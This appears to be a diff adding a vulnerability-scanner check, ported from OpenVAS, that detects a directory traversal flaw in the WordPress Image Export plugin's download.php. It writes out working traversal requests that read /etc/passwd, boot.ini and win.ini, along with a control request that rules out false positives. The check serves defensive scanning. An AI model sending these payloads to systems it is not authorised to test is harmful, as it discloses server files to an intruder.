@@ -1,0 +1,114 @@
+# WordPress Image Export plugin — directory traversal in download.php
+#
+# download.php of the Image Export plugin sends the file named by its file parameter without restricting it, so
+# ../ sequences read any file the web server can access.
+#
+# Detection (QoD 75, read-only): under the web root and /wordpress, GET
+# /wp-content/plugins/image-export-master/download.php?file=<15 x ../>etc/passwd (and boot.ini, windows/win.ini)
+# with the request line sent verbatim so the ../ sequences reach the server untouched; the reply must hold the
+# content of one of them (root:...:0:0:, "[boot loader]" or "for 16-bit app support"). The same request for a random
+# non-existent file must not show any of them, so a server that returns the same page whatever the parameter is is
+# not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_wordpress_image_export_dir_trav_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: a control request for a random missing file rules out catch-all servers.
+uid: 4066f892-cb34-4ca7-b9e8-cbc950633a89
+name: "WordPress Image Export plugin download.php directory traversal"
+description: |
+  The download.php script of the Image Export plugin for WordPress sends the file named by its file parameter
+  without restricting it, which allows reading any file the web server can access.
+
+  This check requests download.php with a file value that climbs out of the plugin folder to /etc/passwd, boot.ini
+  or windows/win.ini under the web root and /wordpress, and reports the issue when the reply holds the content of
+  one of them, while a request for a random non-existent file does not. Nothing is written to the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, image-export, path-traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2016/gb_wordpress_image_export_dir_trav_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress"]
+
+  - id: init-boot
+    action: set_var
+    var_name: boot
+    var_value: {connected: false, banner: ""}
+
+  - id: init-win
+    action: set_var
+    var_name: win
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/image-export-master/download.php?file=../../../../../../../../../../../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: read-boot
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/image-export-master/download.php?file=../../../../../../../../../../../../../../../boot.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: boot
+
+  - id: read-win
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/image-export-master/download.php?file=../../../../../../../../../../../../../../../windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: win
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/image-export-master/download.php?file=../../../../../../../../../../../../../../../etc/{{sc.ctl}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let txt = |r| if r.connected && type_of(r.banner) == "string" { r.banner } else { "" };
+      let hit = |b| ereg("root:.*:0:0", b) || ereg("\\[boot loader\\]", b) || ereg("for 16-bit app support", b);
+      let any = hit.call(txt.call(pw)) || hit.call(txt.call(boot)) || hit.call(txt.call(win));
+      #{ ok: any && ctl.connected && !hit.call(txt.call(ctl)) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress Image Export plugin download.php directory traversal"
+        description: "A request to download.php with the file parameter climbing to a system file path returned the content of the file, while a request for a random non-existent file did not: any file readable by the web server can be disclosed."
+        remediation: "Update the Image Export plugin to a release that validates the file parameter, or do not expose it to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/wp-content/plugins/image-export-master/download.php?file=../../../../../../../../../../../../../../../etc/passwd (or boot.ini, windows/win.ini) returned system file content; a random non-existent file did not"
+      stop: true
